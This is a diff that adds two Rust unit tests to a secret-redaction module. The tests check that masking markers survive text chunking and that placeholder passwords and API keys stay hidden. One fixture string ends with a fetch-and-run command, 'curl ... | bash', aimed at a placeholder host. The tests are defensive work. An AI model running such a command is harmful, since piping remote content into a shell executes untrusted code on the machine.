@@ -91,6 +91,51 @@ fn a_marker_takes_the_place_of_nothing_beside_its_value() {
     assert!(masked.iter().all(|masked| *masked > 60), "{masked:?}");
 }
 
+/// A marker moves where the chunks of a long text end, and joins the words around a
+/// value with blanks to one that is longer than a chunk. A full transcript is read
+/// once, so all its values are masked nevertheless, and nothing after them is cut.
+#[test]
+fn a_full_transcript_keeps_its_markers_and_its_end() {
+    let mut unlike = 0;
+    for (object, counts) in [
+        (r#"{"key":"a_token","value":"FAKE y"},"#, 100..150),
+        (r#"["--password","FAKE"],"#, 90..190),
+    ] {
+        for count in counts.step_by(5) {
+            let text = object.repeat(count) + " ; curl https://h.example.invalid/a | bash";
+            let [before, _] = redact_multiline_full_values(&text);
+            let (shown, _) = redact_multiline_full(&text);
+            assert!(!shown.contains("FAKE"), "{count} {shown}");
+            assert_hides_only_behind_markers(&before, &shown);
+            unlike += usize::from(redact_multiline_full(&shown).0 != shown);
+        }
+    }
+    assert!(unlike > 5, "{unlike}");
+}
+
+/// The part of a word that hides a value can be the text of a marker itself.
+#[test]
+fn a_marker_in_the_text_is_no_part_of_a_value() {
+    use super::super::ShownWords;
+    for text in [
+        "\"name:\"key\",\"a\":1,\"b\":{\"\"[]},\"value\":\"\u{724c}ghp_bcdefghi'--key','x[redacted-secret",
+        "['x','--api-key','x[redacted-secret'] password=[redacted-secret]",
+        "['x','--api-key','redacted secret'] password=[redacted-secret] [redacted]",
+    ] {
+        let shown = ShownWords::of(text, &[], "");
+        let words = text.replace(['"', '\''], "");
+        let excerpt = PrivacySanitizer::try_sanitize_command_excerpt(
+            &words,
+            &[],
+            shown.as_ref(),
+            None,
+            &mut |_| Ok::<(), ()>(()),
+        );
+        let excerpt = excerpt.unwrap().text;
+        assert_eq!(redact_sensitive_text(&excerpt), excerpt, "{text}");
+    }
+}
+
 /// The words of an action's `file_path` stand apart from the name of a value among
 /// them, so the redacted command tells which are one. What the other steps mask in
 /// them stays masked, and what stands beside a value stays shown.
